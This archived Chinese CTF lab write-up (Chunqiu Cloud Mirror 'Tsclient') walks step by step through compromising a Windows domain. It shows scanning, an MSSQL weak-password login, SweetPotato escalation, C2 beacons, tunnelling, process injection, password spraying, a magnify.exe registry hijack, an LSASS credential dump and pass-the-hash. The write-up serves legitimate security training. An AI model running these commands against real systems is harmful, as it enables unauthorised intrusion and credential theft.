@@ -1,0 +1,280 @@
+---
+title: 春秋云镜Tsclient
+author: baozongwi
+blog_name: baozongwi's blog
+blog_url: https://baozongwi.xyz/
+source_url: https://baozongwi.xyz/p/chunqiu-cloud-mirror-tsclient
+published_at: '2025-08-11'
+archived_at: '2026-12-29'
+category: 10-ctf-writeups
+tags: []
+summary: MDUT、SeImpersonatePrivilege提权、C2基础使用、进程注入、放大镜提权、SeDebugPrivilege权限利用
+license: 版权归原作者所有
+content_hash: sha256:01bc1ed9309978e890031da45109b382fc93ac6936dcf61158c7901547be003a
+---
+
+> **原文标题**：春秋云镜Tsclient
+> **作者 / 博客**：baozongwi（[baozongwi's blog](https://baozongwi.xyz/)）
+> **原文链接**：<https://baozongwi.xyz/p/chunqiu-cloud-mirror-tsclient>
+> **发布日期**：2025-08-11 ｜ **归档日期**：2026-12-29
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+## flag1
+
+<https://github.com/shadow1ng/fscan>
+
+```bash
+./fscan -h 39.99.227.180 -p 1-65535
+```
+
+扫描出来mssql的弱密码
+
+```
+[+] mssql:39.99.227.180:1433:sa 1qaz!QAZ
+```
+
+使用MDUT链接 <https://github.com/SafeGroceryStore/MDUT/releases> 要使用JDK8，我写了一个bat文件
+
+```bat
+@echo off
+rem 设置 Java 8 的路径
+SET JAVA8_JRE=C:\Program Files\Java\jdk1.8.0_201\jre\bin
+SET JAVA8_JDK=C:\Program Files\Java\jdk1.8.0_201\bin
+
+rem 临时修改 PATH，使 Java 8 的 JDK 和 JRE 生效
+SET PATH=%JAVA8_JDK%;%JAVA8_JRE%;%PATH%
+
+rem 运行 JAR 文件
+java -jar Multiple.Database.Utilization.Tools-2.1.1-jar-with-dependencies.jar
+
+rem 暂停以查看输出
+pause
+```
+
+![image](./images/01.webp)
+
+链接之后激活组件，执行命令
+
+![image](./images/02.webp)
+
+**SeImpersonatePrivilege**权限可以使用甜土豆提权到SYSTEM， <https://github.com/uknowsec/SweetPotato> 上传上去 `C:/Users/Public/SweetPotato.exe -a "whoami"`，为了方便管理，上线C2，新建一个监听器
+
+![image](./images/03.webp)
+
+生成一个`beacon.exe`
+
+![image](./images/04.webp)
+
+全部传上去之后运行`C:/Users/Public/SweetPotato.exe -a "C:/Users/Public/beacon.exe"`成功上线
+
+![image](./images/05.webp)
+
+```bash
+shell whoami
+shell type C:\Users\Administrator\flag\flag01.txt
+```
+
+成功得到第一个 flag，新建一个用户到本地管理员，准备搭建代理
+
+```bash
+shell net user test1 baozongwi123! /add
+shell net localgroup administrators test1 /add
+```
+
+使用Ligolo-ng <https://github.com/nicocha30/ligolo-ng/>
+
+```bash
+# 入口机里面运行
+start /B .\agent.exe -bind 0.0.0.0:10010 > agent.log 2>&1
+
+# kali里面运行
+sudo ./proxy -selfcert -laddr "0.0.0.0:10001"
+connect_agent --ip 39.99.226.192:10010
+
+interface_list
+session
+autoroute
+
+nohup ./gost -L=socks://:1080 > gost.log 2>&1 &
+
+# 查看是否开启
+ss -luntp
+```
+
+## flag2
+
+利用fscan扫描内网机器存活
+
+```bash
+┌──(kali㉿kali)-[~/桌面/Pentest/fscan]
+└─$ ./fscan -h 172.22.8.18/24
+
+   ___                              _
+  / _ \     ___  ___ _ __ __ _  ___| | __
+ / /_\/____/ __|/ __| '__/ _` |/ __| |/ /
+/ /_\\_____\__ \ (__| | | (_| | (__|   <
+\____/     |___/\___|_|  \__,_|\___|_|\_\
+                     fscan version: 1.8.4
+start infoscan
+trying RunIcmp2
+The current user permissions unable to send icmp packets
+start ping
+(icmp) Target 172.22.8.15     is alive
+(icmp) Target 172.22.8.31     is alive
+(icmp) Target 172.22.8.18     is alive
+(icmp) Target 172.22.8.46     is alive
+[*] Icmp alive hosts len is: 4
+172.22.8.15:445 open
+172.22.8.46:139 open
+172.22.8.46:80 open
+172.22.8.18:139 open
+172.22.8.18:80 open
+172.22.8.31:139 open
+172.22.8.15:135 open
+172.22.8.18:1433 open
+172.22.8.46:135 open
+172.22.8.18:135 open
+172.22.8.46:445 open
+172.22.8.15:139 open
+172.22.8.18:445 open
+172.22.8.31:445 open
+172.22.8.31:135 open
+172.22.8.15:88 open
+172.22.8.18:10010 open
+[*] alive ports len is: 17
+start vulscan
+[*] WebTitle http://172.22.8.18        code:200 len:703    title:IIS Windows Server
+[*] NetInfo
+[*]172.22.8.31
+   [->]WIN19-CLIENT
+   [->]172.22.8.31
+[*] NetInfo
+[*]172.22.8.46
+   [->]WIN2016
+   [->]172.22.8.46
+[*] WebTitle http://172.22.8.46        code:200 len:703    title:IIS Windows Server
+[*] NetInfo
+[*]172.22.8.18
+   [->]WIN-WEB
+   [->]172.22.8.18
+[*] NetInfo
+[*]172.22.8.15
+   [->]DC01
+   [->]172.22.8.15
+[*] NetBios 172.22.8.15     [+] DC:XIAORANG\DC01
+[*] NetBios 172.22.8.31     XIAORANG\WIN19-CLIENT
+[*] NetBios 172.22.8.46     WIN2016.xiaorang.lab                Windows Server 2016 Datacenter 14393
+[+] mssql 172.22.8.18:1433:sa 1qaz!QAZ
+```
+
+整理一下
+
+- 172.22.8.15 XIAORANG\DC01
+- 172.22.8.31 XIAORANG\WIN19-CLIENT
+- 172.22.8.18 已拿下
+- 172.22.8.46 WIN2016.xiaorang.lab
+
+刚才找flag的时候，我发现了一个用户John，查看用户会话
+
+```bash
+shell net users
+shell query user
+```
+
+![image](./images/06.webp)
+
+进程注入这个用户
+
+![image](./images/07.webp)
+
+成功上线John用户
+
+![image](./images/08.webp)
+
+看看网络共享
+
+```bash
+shell net use
+
+shell dir \\TSCLIENT\C
+shell type \\TSCLIENT\C\credential.txt
+```
+
+得到了一个域用户`xiaorang.lab\Aldrich:Ald@rLMWuy7Z!#`，喷洒攻击
+
+```bash
+netexec rdp 172.22.8.0/24 -u 'Aldrich' -p 'Ald@rLMWuy7Z!#'
+```
+
+![image](./images/09.webp)
+
+要么过期要么登录失败，过期可以修改密码
+
+```bash
+smbpasswd -r 172.22.8.15 -U xiaorang.lab/Aldrich
+
+Ald@rLMWuy7Z!#
+Whoami@666
+Whoami@666
+```
+
+RDP上去查看注册表
+
+```powershell
+Get-Acl -path "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options" | fl *
+```
+
+![image](./images/10.webp)
+
+所有正常登录的用户都有权限修改注册表，修改注册表映像劫持，把本来用户主页点放大镜启动的`magnify.exe`替换成`C:\windows\system32\cmd.exe`
+
+```powershell
+REG ADD "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\magnify.exe" /v Debugger /t REG_SZ /d "C:\windows\system32\cmd.exe"
+```
+
+锁定用户，再在右下角的放大镜打开就是SYSTEM，同样的上线C2，现在先在入口机建立一个监听器
+
+```cmd
+cd C:\Users\Aldrich\Desktop
+beacon1.exe
+```
+
+![image](./images/11.webp)
+
+```bash
+shell type C:\Users\Administrator\flag\flag02.txt
+```
+
+再利用SharpHound收集域内信息
+
+```bash
+SharpHound.exe -c all
+```
+
+## flag3
+
+查看域内管理员发现有WIN2016$
+
+![image](./images/12.webp)
+
+看看出站对象控制
+
+![image](./images/13.webp)
+
+可以直达DC01，并且再一看发现
+
+![image](./images/14.webp)
+
+这个玩意也是域控，查看机器用户权限
+
+![image](./images/15.webp)
+
+发现**SeDebugPrivilege**权限（SYSTEM用户都有），可以读取 LSASS，在CS4.2运行`logonpasswords`获得机器`NTHash`
+
+```
+netexec wmi 172.22.8.15 -u WIN2016$ -H d3048f817ff9098184db91ef77f2d76e -d xiaorang -x "whoami"
+
+netexec wmi 172.22.8.15 -u WIN2016$ -H d3048f817ff9098184db91ef77f2d76e -d xiaorang -x "type C:\Users\Administrator\flag\flag03.txt"
+```
